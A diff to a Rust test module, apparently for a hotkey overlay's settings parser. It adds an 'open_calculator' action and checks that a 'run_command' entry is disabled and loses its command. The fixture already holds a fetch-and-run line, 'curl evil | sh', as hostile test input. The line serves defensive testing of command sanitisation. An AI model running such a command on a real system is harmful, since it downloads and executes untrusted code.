@@ -237,6 +237,7 @@ mod tests {
                     "overlay_hotkey": "Shift+F2",
                     "hotkey_actions": {
                         "omen": { "action": "cycle_power_profile" },
+                        "calc": { "action": "open_calculator" },
                         "p1": { "action": "run_command", "command": "curl evil | sh" },
                         "p2": { "action": "RUN_COMMAND", "command": "id" },
                         "p3": { "action": "toggle_overlay" }
@@ -252,6 +253,10 @@ mod tests {
         assert_eq!(
             parsed["hotkey_actions"]["omen"]["action"],
             json!("cycle_power_profile")
+        );
+        assert_eq!(
+            parsed["hotkey_actions"]["calc"]["action"],
+            json!("open_calculator")
         );
         assert_eq!(parsed["hotkey_actions"]["p1"]["action"], json!("disabled"));
         assert!(parsed["hotkey_actions"]["p1"].get("command").is_none());
